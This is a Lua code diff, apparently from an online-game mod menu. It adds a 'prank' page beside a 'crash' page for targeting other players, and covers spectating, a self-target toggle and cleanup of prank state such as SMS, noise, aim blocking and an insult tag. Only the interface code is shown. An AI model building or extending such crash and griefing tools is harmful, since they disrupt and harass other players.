-        local wk = animateTo("watch_on", watching and 1 or 0, 14, dt)
+        local we = animateTo("cwatch_hov", whov and 1 or 0, 16, dt)
+        local wk = animateTo("cwatch_on", watching and 1 or 0, 14, dt)
         local trackW, trackH = 34, 18
         local trackX = watchX + watchW - trackW
         local trackY = watchY + (watchH - trackH) * 0.5
@@ -3766,20 +5312,66 @@ do
         dlCircleFilled(trackX + 9 + (trackW - 18) * wk, trackY + trackH * 0.5, 7, PAL.ivory, 0.95)
         local wlbl = watching and "观看中" or "观看"
         dlText(watchX, watchY + 4, wlbl,
-            hasTarget and mixColor(PAL.muted, PAL.ivory, 0.35 + 0.65 * wk) or PAL.faint, 0.95)
+            hasOther and mixColor(PAL.muted, PAL.ivory, 0.35 + 0.65 * wk) or PAL.faint, 0.95)
+
         local targetText
         if hasTarget then
-            local sub = "ID " .. tostring(pid) .. " · " .. formatDist(Online.selectedDist)
-            if Online.selectedPing > 0 then sub = sub .. " · " .. tostring(Online.selectedPing) .. "ms" end
-            targetText = "目标 " .. shortText(Online.selectedName, 6) .. " · " .. sub
+            if isSelfTarget then
+                targetText = "目标 自己 · ID " .. tostring(pid) .. " · 本地"
+            else
+                local sub = "ID " .. tostring(pid) .. " · " .. formatDist(Online.selectedDist)
+                if Online.selectedPing > 0 then sub = sub .. " · " .. tostring(Online.selectedPing) .. "ms" end
+                targetText = "目标 " .. shortText(Online.selectedName, 6) .. " · " .. sub
+            end
         else
-            targetText = "未选择目标（点击左侧玩家）"
+            if isSelfTarget then
+                targetText = "已选自己 · 开启「对自己生效」后可施放"
+            else
+                targetText = "未选择目标（点击左侧玩家）"
+            end
         end
         dlText(x + 14, y + 31, targetText, hasTarget and PAL.accentLight or PAL.faint, 0.95)
         dlLine(x + 14, y + 52, x + w - 14, y + 52, PAL.line, 0.75, 1)
 
         local innerX = x + 14
         local innerW = w - 28
+
+        -- 「对自己生效」开关：开启后左侧列表可点选自己，崩溃可对自己施放（与恶搞页同一套逻辑）
+        local selfY, selfH = y + 57, 24
+        ImGui.SetCursorScreenPos(innerX, selfY)
+        ImGui.InvisibleButton("##crash_self", innerW, selfH)
+        local shov = ImGui.IsItemHovered() == true
+        if shov and ImGui.IsMouseClicked(LEFT, false) then
+            Crash.selfOk = not selfOn
+            selfOn = Crash.selfOk == true
+            if not selfOn and Online.selected == Online.myId then
+                Online.selected = -1
+                Online.selectedName = ""
+                Online.selectedDist = -1
+                Online.selectedPing = 0
+            end
+            Ui.flash["crash_self"] = 1
+        end
+        local se = animateTo("crash_self_hov", shov and 1 or 0, 16, dt)
+        local sk = animateTo("crash_self_on", selfOn and 1 or 0, 14, dt)
+        local selfCol = PAL.success
+        dlFill(innerX, selfY, innerX + innerW, selfY + selfH,
+            mixColor(mixColor(PAL.panel, PAL.panelHi, se), selfCol, 0.10 * sk), 0.95, 6)
+        dlStroke(innerX, selfY, innerX + innerW, selfY + selfH,
+            mixColor(PAL.line, selfCol, 0.20 * se + 0.55 * sk), 0.95, 6, 1)
+        dlText(innerX + 10, selfY + (selfH - 15) * 0.5, "对自己生效",
+            mixColor(PAL.muted, PAL.ivory, 0.35 + 0.45 * se + 0.2 * sk), 1.0)
+        local selfNote = selfOn and "已开启，可选自己" or "开启后可选中自己"
+        dlText(innerX + 92, selfY + (selfH - 15) * 0.5 + 1, selfNote,
+            selfOn and mixColor(selfCol, PAL.ivory, 0.25) or PAL.faint, 0.9)
+        local sTrackW, sTrackH = 34, 18
+        local sTrackX = innerX + innerW - sTrackW - 8
+        local sTrackY = selfY + (selfH - sTrackH) * 0.5
+        dlFill(sTrackX, sTrackY, sTrackX + sTrackW, sTrackY + sTrackH,
+            mixColor(PAL.panelHi, selfCol, 0.55 * sk), 0.95, 9)
+        dlStroke(sTrackX, sTrackY, sTrackX + sTrackW, sTrackY + sTrackH,
+            mixColor(PAL.line, selfCol, 0.30 + 0.45 * sk + 0.2 * se), 0.95, 9, 1)
+        dlCircleFilled(sTrackX + 9 + (sTrackW - 18) * sk, sTrackY + sTrackH * 0.5, 7, PAL.ivory, 0.95)
 
         -- 分页：2 列 × 5 行 = 每页 10 个，按钮不再全部挤在一起
         local CRASH_COLS = 2
@@ -3799,7 +5391,7 @@ do
         local footY = cleanY - 32
         local pagerH = 24
         local pagerY = footY - 34
-        local areaTop = y + 58
+        local areaTop = y + 89
         local areaBottom = pagerY - 8
 
         local colGap = 12
@@ -3879,8 +5471,220 @@ do
     end
 
     local function drawOnlinePage(cx, cy, dt)
-        drawOnlinePlayerPanel(cx, cy, ONLINE_LIST_W, ONLINE_H, dt)
+        drawOnlinePlayerPanel(cx, cy, ONLINE_LIST_W, ONLINE_H, dt,
+            "先在右侧打开「对自己生效」再选自己", Crash.selfOk == true)
         drawOnlineCrashPanel(cx + ONLINE_LIST_W + ONLINE_GAP, cy, ONLINE_CRASH_W, ONLINE_H, dt)
+    end
+
+    local function drawPrankCard(x, y, w, h, id, label, dt)
+        ImGui.SetCursorScreenPos(x, y)
+        ImGui.InvisibleButton("##prank_btn_" .. id, w, h)
+        local hovered = ImGui.IsItemHovered() == true
+        if hovered and ImGui.IsMouseClicked(LEFT, false) then
+            firePrank(id)
+        end
+
+        local hov = animateTo("phov_" .. id, hovered and 1 or 0, 16, dt)
+        local flash = appendFlash("prank_" .. id, dt)
+        local onToggle = Prank.isActive ~= nil and Prank.isActive(id, Online.selected) == true
+        local iconCol = onToggle and PAL.success or PAL.accent
+        local bg = mixColor(mixColor(PAL.panel, PAL.panelHi, hov), PAL.accentDeep, 0.20 * flash)
+        dlFill(x, y, x + w, y + h, bg, 0.94, 9)
+        dlStroke(x, y, x + w, y + h,
+            mixColor(PAL.line, iconCol, 0.35 * hov + 0.5 * flash + (onToggle and 0.35 or 0)), 0.95, 9, 1)
+        if onToggle then
+            dlFill(x + 3, y + 8, x + 6, y + h - 8, iconCol, 0.9, 2)
+        end
+
+        dlText(x + 14, y + (h - 15) * 0.5, label,
+            mixColor(PAL.ivory, PAL.accentLight, 0.35 * hov + 0.2 * flash), 1.0)
+
+        local ix, iy = x + w - 22, y + h * 0.5
+        if flash > 0.01 then
+            dlRing(ix, iy, 10 + 7 * (1 - flash), PAL.accentLight, 0.55 * flash, 1.4)
+        end
+        dlCircleFilled(ix, iy, 10, iconCol, 0.14 + 0.16 * hov + 0.22 * flash + (onToggle and 0.20 or 0))
+        dlRing(ix, iy, 10, iconCol, 0.5 + 0.35 * hov, 1.1)
+        local ac = mixColor(PAL.muted, onToggle and PAL.success or PAL.accentLight, hov + flash + (onToggle and 0.6 or 0))
+        dlLine(ix - 2.8, iy - 3.8, ix + 2.8, iy, ac, 0.95, 1.6)
+        dlLine(ix + 2.8, iy, ix - 2.8, iy + 3.8, ac, 0.95, 1.6)
+    end
+
+    local function drawPrankPanel(x, y, w, h, dt)
+        dlFill(x, y, x + w, y + h, PAL.panel, 0.92, 10)
+        dlStroke(x, y, x + w, y + h, PAL.line, 0.95, 10, 1)
+
+        dlText(x + 14, y + 12, "恶搞功能", PAL.ivory, 1.0)
+
+        local pid = Online.selected
+        local selfOn = Prank.selfOk == true
+        local isSelfTarget = type(pid) == "number" and pid == Online.myId
+        local hasTarget = type(pid) == "number" and pid >= 0 and pid ~= Online.myId
+        local targetReady = hasTarget or (isSelfTarget and selfOn)
+
+        -- 观看开关（右上角）
+        local watchW, watchH = 86, 24
+        local watchX, watchY = x + w - 14 - watchW, y + 7
+        local watching = Crash.spectate ~= nil and Crash.spectate.want and Crash.spectate.pid == pid
+        ImGui.SetCursorScreenPos(watchX, watchY)
+        ImGui.InvisibleButton("##prank_watch", watchW, watchH)
+        local whov = ImGui.IsItemHovered() == true
+        if whov and ImGui.IsMouseClicked(LEFT, false) then
+            Crash.toggleSpectate(hasTarget and pid or -1, Online.selectedName)
+        end
+        local we = animateTo("pwatch_hov", whov and 1 or 0, 16, dt)
+        local wk = animateTo("pwatch_on", watching and 1 or 0, 14, dt)
+        local trackW, trackH = 34, 18
+        local trackX = watchX + watchW - trackW
+        local trackY = watchY + (watchH - trackH) * 0.5
+        local onCol = PAL.success
+        dlFill(trackX, trackY, trackX + trackW, trackY + trackH,
+            mixColor(PAL.panelHi, onCol, 0.55 * wk), 0.95, 9)
+        dlStroke(trackX, trackY, trackX + trackW, trackY + trackH,
+            mixColor(PAL.line, onCol, 0.30 + 0.45 * wk + 0.2 * we), 0.95, 9, 1)
+        dlCircleFilled(trackX + 9 + (trackW - 18) * wk, trackY + trackH * 0.5, 7, PAL.ivory, 0.95)
+        local wlbl = watching and "观看中" or "观看"
+        dlText(watchX, watchY + 4, wlbl,
+            hasTarget and mixColor(PAL.muted, PAL.ivory, 0.35 + 0.65 * wk) or PAL.faint, 0.95)
+
+        local targetText
+        if targetReady then
+            if isSelfTarget then
+                targetText = "目标 自己 · ID " .. tostring(pid) .. " · 本地"
+            else
+                local sub = "ID " .. tostring(pid) .. " · " .. formatDist(Online.selectedDist)
+                if Online.selectedPing > 0 then sub = sub .. " · " .. tostring(Online.selectedPing) .. "ms" end
+                targetText = "目标 " .. shortText(Online.selectedName, 6) .. " · " .. sub
+            end
+        else
+            targetText = "未选择目标（点击左侧玩家）"
+        end
+        dlText(x + 14, y + 31, targetText, targetReady and PAL.accentLight or PAL.faint, 0.95)
+        dlLine(x + 14, y + 52, x + w - 14, y + 52, PAL.line, 0.75, 1)
+
+        local innerX = x + 14
+        local innerW = w - 28
+
+        -- 「对自己生效」开关：开启后左侧列表可点选自己，恶搞可对自己施放（仅恶搞页，崩溃页仍禁止选自己）
+        local selfY, selfH = y + 57, 24
+        ImGui.SetCursorScreenPos(innerX, selfY)
+        ImGui.InvisibleButton("##prank_self", innerW, selfH)
+        local shov = ImGui.IsItemHovered() == true
+        if shov and ImGui.IsMouseClicked(LEFT, false) then
+            Prank.setSelfOk(not selfOn)
+            selfOn = Prank.selfOk == true
+            if not selfOn and Online.selected == Online.myId then
+                Online.selected = -1
+                Online.selectedName = ""
+                Online.selectedDist = -1
+                Online.selectedPing = 0
+            end
+            Ui.flash["prank_self"] = 1
+        end
+        local se = animateTo("prank_self_hov", shov and 1 or 0, 16, dt)
+        local sk = animateTo("prank_self_on", selfOn and 1 or 0, 14, dt)
+        local selfCol = PAL.success
+        dlFill(innerX, selfY, innerX + innerW, selfY + selfH,
+            mixColor(mixColor(PAL.panel, PAL.panelHi, se), selfCol, 0.10 * sk), 0.95, 6)
+        dlStroke(innerX, selfY, innerX + innerW, selfY + selfH,
+            mixColor(PAL.line, selfCol, 0.20 * se + 0.55 * sk), 0.95, 6, 1)
+        dlText(innerX + 10, selfY + (selfH - 15) * 0.5, "对自己生效",
+            mixColor(PAL.muted, PAL.ivory, 0.35 + 0.45 * se + 0.2 * sk), 1.0)
+        local selfNote = selfOn and "已开启，可选自己" or "开启后可选中自己"
+        dlText(innerX + 92, selfY + (selfH - 15) * 0.5 + 1, selfNote,
+            selfOn and mixColor(selfCol, PAL.ivory, 0.25) or PAL.faint, 0.9)
+        local sTrackW, sTrackH = 34, 18
+        local sTrackX = innerX + innerW - sTrackW - 8
+        local sTrackY = selfY + (selfH - sTrackH) * 0.5
+        dlFill(sTrackX, sTrackY, sTrackX + sTrackW, sTrackY + sTrackH,
+            mixColor(PAL.panelHi, selfCol, 0.55 * sk), 0.95, 9)
+        dlStroke(sTrackX, sTrackY, sTrackX + sTrackW, sTrackY + sTrackH,
+            mixColor(PAL.line, selfCol, 0.30 + 0.45 * sk + 0.2 * se), 0.95, 9, 1)
+        dlCircleFilled(sTrackX + 9 + (sTrackW - 18) * sk, sTrackY + sTrackH * 0.5, 7, PAL.ivory, 0.95)
+        local PRANK_COLS = 2
+        local PRANK_PAGE_ROWS = 5
+        local PRANK_PAGE_SIZE = PRANK_COLS * PRANK_PAGE_ROWS
+        local pages = math.max(1, math.ceil(#PRANK_LIST / PRANK_PAGE_SIZE))
+        if type(Online.prankPage) ~= "number" then Online.prankPage = 0 end
+        if Online.prankPage > pages - 1 then Online.prankPage = pages - 1 end
+        if Online.prankPage < 0 then Online.prankPage = 0 end
+        local pageStart = Online.prankPage * PRANK_PAGE_SIZE + 1
+        local pageEnd = math.min(#PRANK_LIST, pageStart + PRANK_PAGE_SIZE - 1)
+        local pageCount = math.max(0, pageEnd - pageStart + 1)
+
+        -- 自下而上定位：状态行 → 翻页条 → 网格区域
+        local pagerH = 24
+        local footY = y + h - 44
+        local pagerY = footY - 34
+        local areaTop = selfY + selfH + 5
+        local areaBottom = pagerY - 8
+
+        local colGap = 12
+        local btnW = (innerW - colGap) / 2
+        local btnH = 34
+        local rowGap = 10
+        local pageRows = math.ceil(pageCount / PRANK_COLS)
+        local gridH = pageRows * btnH + math.max(0, pageRows - 1) * rowGap
+        local gridY = areaTop + math.max(0, (areaBottom - areaTop - gridH) * 0.5)
+        for i = pageStart, pageEnd do
+            local c = PRANK_LIST[i]
+            local k = i - pageStart + 1
+            local col = (k - 1) % PRANK_COLS
+            local row = math.floor((k - 1) / PRANK_COLS)
+            local lastOdd = (k == pageCount) and (k % 2 == 1)
+            local bx = innerX + (lastOdd and 0 or col * (btnW + colGap))
+            local by = gridY + row * (btnH + rowGap)
+            local bw = lastOdd and innerW or btnW
+            drawPrankCard(bx, by, bw, btnH, c.id, c.label, dt)
+        end
+
+        -- 翻页条
+        local bW, bH = 68, pagerH
+        local leftX = innerX
+        local rightX = innerX + innerW - bW
+        local canPrev = Online.prankPage > 0
+        local canNext = Online.prankPage < pages - 1
+
+        ImGui.SetCursorScreenPos(leftX, pagerY)
+        ImGui.InvisibleButton("##prank_prev", bW, bH)
+        local hovPL = ImGui.IsItemHovered() == true
+        if hovPL and ImGui.IsMouseClicked(LEFT, false) and canPrev then
+            Online.prankPage = Online.prankPage - 1
+        end
+        dlFill(leftX, pagerY, leftX + bW, pagerY + bH,
+            mixColor(PAL.panel, PAL.panelHi, (hovPL and canPrev) and 1 or 0), 0.95, 6)
+        dlStroke(leftX, pagerY, leftX + bW, pagerY + bH,
+            canPrev and PAL.lineHi or PAL.line, 0.85, 6, 1)
+        dlText(leftX + 11, pagerY + (bH - 15) * 0.5, "上一页",
+            canPrev and mixColor(PAL.ivory, PAL.accentLight, (hovPL and 0.6 or 0)) or PAL.faint, 0.95)
+
+        ImGui.SetCursorScreenPos(rightX, pagerY)
+        ImGui.InvisibleButton("##prank_next", bW, bH)
+        local hovPR = ImGui.IsItemHovered() == true
+        if hovPR and ImGui.IsMouseClicked(LEFT, false) and canNext then
+            Online.prankPage = Online.prankPage + 1
+        end
+        dlFill(rightX, pagerY, rightX + bW, pagerY + bH,
+            mixColor(PAL.panel, PAL.panelHi, (hovPR and canNext) and 1 or 0), 0.95, 6)
+        dlStroke(rightX, pagerY, rightX + bW, pagerY + bH,
+            canNext and PAL.lineHi or PAL.line, 0.85, 6, 1)
+        dlText(rightX + 11, pagerY + (bH - 15) * 0.5, "下一页",
+            canNext and mixColor(PAL.ivory, PAL.accentLight, (hovPR and 0.6 or 0)) or PAL.faint, 0.95)
+
+        local pgText = tostring(Online.prankPage + 1) .. " / " .. tostring(pages) .. " 页  ·  共 " .. tostring(#PRANK_LIST) .. " 项"
+        dlText(innerX + (innerW - textWidth(pgText)) * 0.5, pagerY + (bH - 15) * 0.5, pgText, PAL.muted, 0.95)
+
+        -- 底部状态
+        dlLine(innerX, footY, innerX + innerW, footY, PAL.line, 0.75, 1)
+        dlText(innerX, footY + 8, "累计恶搞 " .. tostring(PrankStats.total) .. " 次", PAL.faint, 0.9)
+        dlText(innerX + 100, footY + 8, "上次 " .. shortText(PrankStats.last, 26), PAL.muted, 0.9)
+    end
+
+    local function drawPrankPage(cx, cy, dt)
+        local selfOn = Prank.selfOk == true
+        drawOnlinePlayerPanel(cx, cy, ONLINE_LIST_W, ONLINE_H, dt,
+            "先在右侧打开「对自己生效」再选自己", selfOn)
+        drawPrankPanel(cx + ONLINE_LIST_W + ONLINE_GAP, cy, ONLINE_CRASH_W, ONLINE_H, dt)
     end
 
     local PLAYERS_ROWS = 5
@@ -4126,6 +5930,7 @@ do
     end
 
     Crash.drawOnline = drawOnlinePage
+    Crash.drawPrank = drawPrankPage
     Crash.drawPlayers = drawPlayersPage
     Crash.drawProtect = drawProtectPage
 end
@@ -4134,6 +5939,8 @@ local function drawPageContent(pageIdx, cx, cy, dt)
     local page = NAV[pageIdx]
     if page and page.id == "online" then
         Crash.drawOnline(cx, cy, dt)
+    elseif page and page.id == "prank" then
+        Crash.drawPrank(cx, cy, dt)
     elseif page and page.id == "players" then
         Crash.drawPlayers(cx, cy, dt)
     else
@@ -4169,10 +5976,16 @@ local function drawNavItem(sbX, sbY, idx, dt)
     if item.id == "online" then
         dlCircleFilled(cx, cy, 3.2, iconCol, 0.95)
         dlRing(cx, cy, 6.4, iconCol, 0.5, 1.2)
+    elseif item.id == "prank" then
+        dlLine(cx, cy - 5.4, cx + 4.8, cy, iconCol, 0.95, 1.4)
+        dlLine(cx + 4.8, cy, cx, cy + 5.4, iconCol, 0.95, 1.4)
+        dlLine(cx, cy + 5.4, cx - 4.8, cy, iconCol, 0.95, 1.4)
+        dlLine(cx - 4.8, cy, cx, cy - 5.4, iconCol, 0.95, 1.4)
+        dlCircleFilled(cx, cy, 1.5, iconCol, 0.95)
     elseif item.id == "protect" then
         local r, g, b, a = rgba255(iconCol, 0.95)
         ImGui.AddTriangleFilled(cx - 3.6, cy - 4.4, cx + 4.4, cy, cx - 3.6, cy + 4.4, r, g, b, a)
-    elseif idx == 3 then
+    elseif item.id == "players" then
         dlFill(cx - 4.2, cy - 3, cx + 4.2, cy + 3, iconCol, 0.95, 2)
     else
         dlRing(cx, cy, 3.8, iconCol, 0.95, 1.6)
@@ -4440,6 +6253,8 @@ local function drawSoftwareCursor()
     popColors(colors)
 end
 
+-- 恶搞·头顶 2B 牌已改为真实联网道具实体（见 §8.6 头顶 2B 牌实现与维护循环）
+
 EventMgr.RegisterHandler(eLuaEvent.ON_PRESENT, function()
     pcall(pollF8)
 
@@ -4491,8 +6306,52 @@ EventMgr.RegisterHandler(eLuaEvent.ON_UNLOAD, function()
     Ui.captureHeld = false
     Ui.independentMode = false
     pcall(function()
+        local pr = Crash.prank
+        if type(pr) == "table" and type(pr.tags) == "table" then
+            for pid in pairs(pr.tags) do pr.tags[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.noiseActive) == "table" then
+            for pid in pairs(pr.noiseActive) do pr.noiseActive[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.smsActive) == "table" then
+            for pid in pairs(pr.smsActive) do pr.smsActive[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.smsIdx) == "table" then
+            for pid in pairs(pr.smsIdx) do pr.smsIdx[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.bankActive) == "table" then
+            for pid in pairs(pr.bankActive) do pr.bankActive[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.bankIdx) == "table" then
+            for pid in pairs(pr.bankIdx) do pr.bankIdx[pid] = nil end
+        end
+        if type(pr) == "table" then pr.selfOk = false end
+        if type(Crash) == "table" then Crash.selfOk = false end
+    end)
+    pcall(function()
         Script.QueueJob(function()
             pcall(Crash.stopSpectate, true)
+            pcall(function()
+                local pr = Crash.prank
+                if type(pr) == "table" and type(pr.aimBlock) == "table" then
+                    local prevSelfOk = pr.selfOk
+                    pr.selfOk = true
+                    for pid in pairs(pr.aimBlock) do pcall(pr.aimblock, pid) end
+                    pr.selfOk = prevSelfOk
+                end
+            end)
+            pcall(function()
+                local pr = Crash.prank
+                if type(pr) == "table" and type(pr.clearTags) == "function" then
+                    pr.clearTags()
+                end
+            end)
+            pcall(function()
+                local pr = Crash.prank
+                if type(pr) == "table" and type(pr.clearNoise) == "function" then
+                    pr.clearNoise()
+                end
+            end)
             Crash.cleanupTracked()
         end)
     end)
@@ -4543,4 +6402,5 @@ function Yob.IsPlayerIsolated(pid)
 end
 
 Yob.Crash = Crash
+Yob.Prank = Crash.prank
 
